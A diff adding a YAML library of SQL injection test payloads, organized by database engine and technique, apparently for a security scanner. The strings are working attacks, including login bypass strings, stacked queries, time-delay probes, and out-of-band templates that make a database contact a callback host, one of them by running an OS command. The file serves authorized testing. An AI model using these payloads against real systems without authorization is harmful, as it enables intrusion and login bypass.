@@ -1,0 +1,170 @@
+schema_version: "1.0.0"
+updated_at: "2026-12-23"
+description: "Non-destructive, database-aware SQL injection test payloads organized by engine and attack category"
+
+categories:
+  error_based:
+    description: "Safe syntax and type-conversion probes designed to elicit engine-specific SQL error signatures without modifying data"
+    engines:
+      common:
+        - id: "SQLI-ERR-01"
+          payload: "'"
+          expected_signals: ["sql syntax", "unclosed quotation", "sqlite_error", "ora-", "pg_query", "sqlstate", "odbc", "mysql", "mariadb", "syntax error"]
+        - id: "SQLI-ERR-02"
+          payload: "\""
+          expected_signals: ["sql syntax", "unclosed quotation", "sqlite_error", "ora-", "syntax error"]
+        - id: "SQLI-ERR-03"
+          payload: "' OR 1=CAST((SELECT 'tirdb_err_canary') AS INTEGER)--"
+          expected_signals: ["invalid input syntax for type integer", "conversion failed", "tirdb_err_canary", "ora-01722"]
+      mysql:
+        - id: "SQLI-ERR-MYSQL-01"
+          payload: "' AND EXTRACTVALUE(1, CONCAT(0x7e, 'tirdb_canary', 0x7e))-- -"
+          expected_signals: ["xpath syntax error", "tirdb_canary", "you have an error in your sql syntax"]
+        - id: "SQLI-ERR-MYSQL-02"
+          payload: "' AND UPDATEXML(1, CONCAT(0x7e, 'tirdb_canary', 0x7e), 1)-- -"
+          expected_signals: ["xpath syntax error", "tirdb_canary"]
+      mariadb:
+        - id: "SQLI-ERR-MARIA-01"
+          payload: "' AND EXTRACTVALUE(1, CONCAT(0x7e, 'tirdb_canary', 0x7e))-- -"
+          expected_signals: ["xpath syntax error", "tirdb_canary", "mariadb"]
+      postgresql:
+        - id: "SQLI-ERR-PG-01"
+          payload: "' AND 1=CAST('tirdb_pg_canary' AS INT)--"
+          expected_signals: ["invalid input syntax for type integer", "tirdb_pg_canary"]
+      mssql:
+        - id: "SQLI-ERR-MSSQL-01"
+          payload: "' AND 1=CONVERT(INT, 'tirdb_mssql_canary')--"
+          expected_signals: ["conversion failed when converting", "tirdb_mssql_canary", "sql server"]
+      oracle:
+        - id: "SQLI-ERR-ORA-01"
+          payload: "' AND 1=UTL_INADDR.GET_HOST_NAME('tirdb_ora_canary') FROM DUAL--"
+          expected_signals: ["ora-", "tirdb_ora_canary"]
+      sqlite:
+        - id: "SQLI-ERR-SQLITE-01"
+          payload: "' AND 1=RANDOMBLOB(0)--"
+          expected_signals: ["sqlite", "unrecognized token", "near"]
+
+  union_based:
+    description: "Read-only UNION SELECT probes using harmless constant canary strings"
+    engines:
+      common:
+        - id: "SQLI-UNION-01"
+          payload: "' UNION SELECT 'tirdb_union_canary'-- -"
+          canary: "tirdb_union_canary"
+        - id: "SQLI-UNION-02"
+          payload: "' UNION SELECT 'tirdb_union_canary', NULL-- -"
+          canary: "tirdb_union_canary"
+        - id: "SQLI-UNION-03"
+          payload: "' UNION SELECT 'tirdb_union_canary', NULL, NULL-- -"
+          canary: "tirdb_union_canary"
+      oracle:
+        - id: "SQLI-UNION-ORA-01"
+          payload: "' UNION SELECT 'tirdb_union_canary' FROM DUAL--"
+          canary: "tirdb_union_canary"
+
+  boolean_blind:
+    description: "Differential true/false predicate pairs verifying control over query WHERE logic"
+    engines:
+      common:
+        - id: "SQLI-BOOL-01"
+          true_payload: "' OR '1'='1'-- -"
+          false_payload: "' AND '1'='2'-- -"
+        - id: "SQLI-BOOL-02"
+          true_payload: "1 OR 1=1"
+          false_payload: "1 AND 1=2"
+        - id: "SQLI-BOOL-03"
+          true_payload: "' OR 41+1=42-- -"
+          false_payload: "' AND 41+1=99-- -"
+
+  time_blind:
+    description: "Bounded, non-blocking timing delay probes (capped <= 2 seconds for safe assessment)"
+    engines:
+      mysql:
+        - id: "SQLI-TIME-MYSQL-01"
+          payload: "' OR SLEEP(1.5)-- -"
+          delay_seconds: 1.5
+      mariadb:
+        - id: "SQLI-TIME-MARIA-01"
+          payload: "' OR SLEEP(1.5)-- -"
+          delay_seconds: 1.5
+      postgresql:
+        - id: "SQLI-TIME-PG-01"
+          payload: "'; SELECT PG_SLEEP(1.5);--"
+          delay_seconds: 1.5
+      mssql:
+        - id: "SQLI-TIME-MSSQL-01"
+          payload: "'; WAITFOR DELAY '0:0:1.5';--"
+          delay_seconds: 1.5
+      oracle:
+        - id: "SQLI-TIME-ORA-01"
+          payload: "' OR 1=DBMS_PIPE.RECEIVE_MESSAGE('tirdb', 1.5)--"
+          delay_seconds: 1.5
+      sqlite:
+        - id: "SQLI-TIME-SQLITE-01"
+          payload: "' OR (SELECT COUNT(*) FROM (SELECT 1 UNION SELECT 2) a, (SELECT 1 UNION SELECT 2) b, (SELECT 1 UNION SELECT 2) c WHERE LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(5000000/2)))))=0--"
+          delay_seconds: 0.4
+
+  out_of_band:
+    description: "Approved OOB callback canary payloads (active only when --oob-callback-host is explicitly authorized)"
+    engines:
+      mysql:
+        - id: "SQLI-OOB-MYSQL-01"
+          payload_template: "' UNION SELECT LOAD_FILE('\\\\\\\\{callback_host}\\\\tirdb_{token}')-- -"
+      postgresql:
+        - id: "SQLI-OOB-PG-01"
+          payload_template: "'; COPY (SELECT '') TO PROGRAM 'nslookup tirdb-{token}.{callback_host}';--"
+      mssql:
+        - id: "SQLI-OOB-MSSQL-01"
+          payload_template: "'; EXEC master..xp_dirtree '\\\\{callback_host}\\tirdb_{token}';--"
+      oracle:
+        - id: "SQLI-OOB-ORA-01"
+          payload_template: "' UNION SELECT UTL_HTTP.REQUEST('http://{callback_host}/tirdb_{token}') FROM DUAL--"
+
+  second_order:
+    description: "Benign canary markers stored via write-side endpoint and evaluated for unsafe reuse on read/profile views"
+    engines:
+      common:
+        - id: "SQLI-2ND-01"
+          store_payload: "tirdb_2nd_marker'\""
+          followup_signals: ["sql syntax", "sqlite_error", "ora-", "syntax error", "unrecognized token"]
+
+  auth_bypass:
+    description: "Safe authentication bypass probes tested on authorized login endpoints"
+    engines:
+      common:
+        - id: "SQLI-AUTH-01"
+          username_payload: "' OR '1'='1'-- -"
+          password_payload: "tirdb_invalid_pass"
+        - id: "SQLI-AUTH-02"
+          username_payload: "admin'--"
+          password_payload: "tirdb_invalid_pass"
+        - id: "SQLI-AUTH-03"
+          username_payload: "' OR 1=1 LIMIT 1-- -"
+          password_payload: "tirdb_invalid_pass"
+
+  parameter_manipulation:
+    description: "ORDER BY, LIMIT, and numeric parameter injection probes"
+    engines:
+      common:
+        - id: "SQLI-PARAM-01"
+          payload: "1,(SELECT CASE WHEN (1=1) THEN 1 ELSE 1*(SELECT 1 UNION SELECT 2) END)"
+          expected_signals: ["subquery returns more than 1 row", "sql syntax", "sqlite_error", "sqlstate", "order by clause"]
+        - id: "SQLI-PARAM-02"
+          payload: "id ASC;--"
+          expected_signals: ["sql syntax", "unterminated quoted string", "order by clause", "sqlite_error"]
+
+  stored_procedure:
+    description: "Probes targeting dynamic SQL inside stored procedures and database query interfaces"
+    engines:
+      common:
+        - id: "SQLI-SP-01"
+          payload: "'; SELECT 'tirdb_sp_canary';--"
+          expected_signals: ["sql syntax", "unclosed quotation", "sqlite_error", "execute immediate", "sp_executesql"]
+      mssql:
+        - id: "SQLI-SP-MSSQL-01"
+          payload: "'; EXEC('SELECT ''tirdb_sp_canary''');--"
+          expected_signals: ["tirdb_sp_canary", "syntax", "unclosed quotation"]
+      postgresql:
+        - id: "SQLI-SP-PG-01"
+          payload: "'; DO $$ BEGIN PERFORM 'tirdb_sp_canary'; END $$;--"
+          expected_signals: ["syntax", "dollar-quoted", "plpgsql"]
